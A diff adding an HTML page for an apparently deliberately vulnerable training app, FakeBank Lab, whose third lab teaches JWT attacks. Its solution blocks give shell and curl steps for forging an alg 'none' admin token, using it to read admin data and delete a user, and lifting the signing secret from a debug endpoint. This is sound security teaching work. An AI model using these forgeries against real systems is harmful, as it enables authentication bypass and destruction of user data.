@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lab 3: JWT Manipulation - FakeBank</title>
+    <link rel="stylesheet" href="/styles.css">
+    <style>
+        .lab-header{background:linear-gradient(135deg,#f59e0b,#d97706);color:#fff;padding:2rem 0;}
+        .exercise{background:#fff;border-radius:10px;padding:2rem;margin:1.5rem 0;box-shadow:0 2px 10px rgba(0,0,0,.08);border-left:4px solid #f59e0b;}
+        .exercise h3{color:#d97706;margin-bottom:.5rem;}.exercise .objective{background:#fffbeb;padding:1rem;border-radius:6px;margin:1rem 0;}
+        .exercise .hint{background:#fef3c7;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #f59e0b;display:none;}
+        .exercise .solution{background:#f0fdf4;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #22c55e;display:none;}
+        .toggle-btn{padding:.4rem .8rem;font-size:.85rem;cursor:pointer;border:1px solid #ddd;border-radius:4px;background:#f9fafb;margin-right:.5rem;}
+        code{background:#1f2937;color:#10b981;padding:.2rem .5rem;border-radius:4px;font-size:.85rem;}
+        pre{background:#1f2937;color:#10b981;padding:1rem;border-radius:6px;overflow-x:auto;margin:1rem 0;}
+        .owasp-ref{display:inline-block;background:#fee2e2;color:#dc2626;padding:.2rem .6rem;border-radius:12px;font-size:.75rem;font-weight:600;margin-bottom:.5rem;}
+        .nav-lab{display:flex;justify-content:space-between;margin:2rem 0;}.nav-lab a{padding:.6rem 1.2rem;background:#2563eb;color:#fff;text-decoration:none;border-radius:6px;}
+        .concept-box{background:#fffbeb;border-left:4px solid #f59e0b;padding:1.5rem;border-radius:0 8px 8px 0;margin:1.5rem 0;}
+        .concept-box h3{color:#d97706;margin-bottom:.5rem;}
+        .jwt-diagram{background:#1f2937;padding:1.5rem;border-radius:8px;margin:1rem 0;text-align:center;}
+        .jwt-diagram .part{display:inline-block;padding:.5rem 1rem;margin:.2rem;border-radius:6px;font-family:monospace;font-size:.9rem;}
+        .jwt-header{background:#ef4444;color:#fff;}.jwt-payload{background:#8b5cf6;color:#fff;}.jwt-signature{background:#3b82f6;color:#fff;}
+    </style>
+</head>
+<body>
+    <header><nav class="navbar"><div class="container"><div class="logo"><h1>🏦 FakeBank Lab</h1></div>
+        <ul class="nav-links"><li><a href="/lab">← Dashboard</a></li><li><a href="/lab/idor">IDOR</a></li><li><a href="/lab/auth">Auth</a></li><li><a href="/lab/jwt" class="active">JWT</a></li><li><a href="/lab/logic">Logic</a></li><li><a href="/lab/xss">XSS</a></li></ul>
+    </div></nav></header>
+
+    <section class="lab-header"><div class="container">
+        <span class="owasp-ref">OWASP A08:2021 — Software & Data Integrity Failures</span>
+        <h1>🎫 Lab 3: JWT (JSON Web Token) Manipulation</h1>
+        <p>A JWT is a digital "passport." Learn to decode it, modify it, and forge it to escalate your privileges.</p>
+    </div></section>
+
+    <main><div class="container">
+
+        <div class="concept-box">
+            <h3>🎫 JWT Structure</h3>
+            <p>A JWT has <strong>3 parts</strong> separated by dots:</p>
+            <div class="jwt-diagram">
+                <span class="part jwt-header">Header</span>
+                <span style="color:#fff;font-size:1.5rem;">.</span>
+                <span class="part jwt-payload">Payload</span>
+                <span style="color:#fff;font-size:1.5rem;">.</span>
+                <span class="part jwt-signature">Signature</span>
+            </div>
+            <ul style="margin-top:1rem;">
+                <li><strong style="color:#ef4444;">Header:</strong> Algorithm used (e.g., HS256) and token type</li>
+                <li><strong style="color:#8b5cf6;">Payload:</strong> The claims — userId, role, email, expiration</li>
+                <li><strong style="color:#3b82f6;">Signature:</strong> Cryptographic proof that the token wasn't tampered with</li>
+            </ul>
+            <p style="margin-top:1rem;">Each part is <strong>Base64URL encoded</strong>. You can decode the header and payload without any key!</p>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 3.1: Generate and Decode a JWT</h3>
+            <span class="owasp-ref">WSTG-SESS-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Get a JWT token and manually decode each part to understand its structure.</div>
+            <ol>
+                <li>Generate a JWT: <code>POST /api/v1/jwt/generate</code> with <code>{"username":"test","password":"test"}</code></li>
+                <li>Copy the token string</li>
+                <li>Split it by the dots into 3 parts</li>
+                <li>Decode each part: <code>echo "PART" | base64 -d</code> (add padding with <code>=</code> if needed)</li>
+                <li>What information is in the payload?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol1')">✅ Show Solution</button>
+            <div id="sol1" class="solution">
+                <pre># Generate token
+curl -X POST http://localhost:3000/api/v1/jwt/generate \
+  -H "Content-Type: application/json" \
+  -d '{"username":"test","password":"test"}'
+
+# The response shows the decoded token:
+# Payload: {"userId":4,"username":"test","role":"user"}
+
+# Manual decode (Node.js):
+# Buffer.from("HEADER_PART", "base64url").toString()
+# Buffer.from("PAYLOAD_PART", "base64url").toString()
+
+# Or use: https://jwt.io to paste and decode visually</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 3.2: Modify the Role Claim</h3>
+            <span class="owasp-ref">WSTG-SESS-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Change <code>"role":"user"</code> to <code>"role":"admin"</code> in your JWT payload.</div>
+            <ol>
+                <li>Take your token from Exercise 3.1</li>
+                <li>Decode the payload (middle part)</li>
+                <li>Change <code>"role":"user"</code> to <code>"role":"admin"</code></li>
+                <li>Re-encode it as Base64URL</li>
+                <li>Try the modified token with the verify endpoint — does the signature check fail?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'hint2')">💡 Show Hint</button>
+            <button class="toggle-btn" onclick="toggle(this,'sol2')">✅ Show Solution</button>
+            <div id="hint2" class="hint">
+                <strong>Hint:</strong> You can use Node.js in the console:
+                <pre>// Decode
+JSON.parse(Buffer.from("PAYLOAD", "base64url").toString())
+// Modify and re-encode
+Buffer.from(JSON.stringify({...payload, role:"admin"})).toString("base64url")</pre>
+            </div>
+            <div id="sol2" class="solution">
+                <pre># The modified token with HS256 will have wrong signature.
+# But wait... Exercise 3.3 shows you how to bypass that!</pre>
+                <p>The server WILL reject it because the signature doesn't match. But there's a vulnerability...</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 3.3: The "Algorithm: None" Attack ⚡</h3>
+            <span class="owasp-ref">WSTG-SESS-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Forge a JWT by changing the algorithm to "none" — bypassing all signature verification!</div>
+            <p><strong>This is a real-world attack!</strong> If the server accepts <code>"alg":"none"</code>, it skips signature verification entirely. You can claim to be anyone.</p>
+            <ol>
+                <li>Create a header: <code>{"alg":"none","typ":"JWT"}</code></li>
+                <li>Create a payload: <code>{"userId":1,"username":"admin","role":"admin"}</code></li>
+                <li>Base64URL encode both</li>
+                <li>Join with dots and add an empty signature: <code>header.payload.</code></li>
+                <li>Send it to the verify endpoint and the admin-data endpoint!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol3')">✅ Show Solution</button>
+            <div id="sol3" class="solution">
+                <pre># Build the forged token in Node.js or browser console:
+# Header: {"alg":"none","typ":"JWT"}
+HEADER=$(echo -n '{"alg":"none","typ":"JWT"}' | base64 | tr -d '=' | tr '+/' '-_')
+# Payload: admin claims
+PAYLOAD=$(echo -n '{"userId":1,"username":"admin","role":"admin"}' | base64 | tr -d '=' | tr '+/' '-_')
+# Token with empty signature
+TOKEN="${HEADER}.${PAYLOAD}."
+
+# Verify it — the server accepts it!
+curl -X POST http://localhost:3000/api/v1/jwt/verify \
+  -H "Content-Type: application/json" \
+  -d "{\"token\":\"$TOKEN\"}"
+
+# Access admin-only data with forged token!
+curl http://localhost:3000/api/v1/jwt/admin-data \
+  -H "Authorization: $TOKEN"
+
+# 🎉 Returns secret admin data with a forged token!</pre>
+                <p><strong>Impact:</strong> Complete authentication bypass. Any user can forge admin tokens.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 3.4: Access Admin-Protected Endpoints</h3>
+            <span class="owasp-ref">WSTG-ATHZ-03</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Use your forged admin JWT to access the admin data endpoint and delete a user.</div>
+            <ol>
+                <li>Use the forged token from Exercise 3.3</li>
+                <li>Access: <code>GET /api/v1/jwt/admin-data</code> with the token in the Authorization header</li>
+                <li>Delete a user: <code>DELETE /api/v1/admin/users/7</code> with the token</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol4')">✅ Show Solution</button>
+            <div id="sol4" class="solution">
+                <pre># Use forged token to delete a user
+curl -X DELETE http://localhost:3000/api/v1/admin/users/7 \
+  -H "Authorization: $TOKEN"
+
+# Server only checks role in JWT claims, not in database!
+# User 7 deleted with a forged token.</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 3.5: Find the JWT Secret</h3>
+            <span class="owasp-ref">WSTG-CONF-05</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Find the JWT signing secret through information disclosure.</div>
+            <ol>
+                <li>Check the debug endpoint: <code>/api/v1/debug</code></li>
+                <li>Look for the JWT_SECRET in the environment variables</li>
+                <li>Use it to forge a properly-signed HS256 token</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol5')">✅ Show Solution</button>
+            <div id="sol5" class="solution">
+                <pre>curl http://localhost:3000/api/v1/debug
+# env.JWT_SECRET: "super-secret-jwt-key-12345"
+
+# Now forge a PROPERLY signed token using the secret:
+# Use jwt.io or Node.js crypto to sign with HS256
+# This creates a valid token that passes all checks</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 3.6: JWT in the Verify Endpoint — Information Leak</h3>
+            <div class="objective"><strong>🎯 Objective:</strong> Use the verify endpoint to learn what algorithms the server accepts.</div>
+            <ol>
+                <li>Send any token to <code>POST /api/v1/jwt/verify</code></li>
+                <li>The response reveals <code>accepted_algorithms</code></li>
+                <li>This tells an attacker exactly which attacks to try!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol6')">✅ Show Solution</button>
+            <div id="sol6" class="solution">
+                <pre># The verify endpoint reveals too much information:
+# "accepted_algorithms": ["HS256", "none", "None", "NONE"]
+# This is an information disclosure vulnerability —
+# the server tells you it accepts "none" algorithm!</pre>
+            </div>
+        </div>
+
+        <div class="nav-lab">
+            <a href="/lab/auth">← Lab 2: Authentication</a>
+            <a href="/lab/logic">Next: Business Logic Flaws →</a>
+        </div>
+    </div></main>
+
+    <footer><div class="container"><p>&copy; 2026 FakeBank Lab. Educational purposes only.</p></div></footer>
+    <script>function toggle(btn,id){const el=document.getElementById(id);el.style.display=el.style.display==='none'||!el.style.display?'block':'none';}</script>
+</body>
+</html>
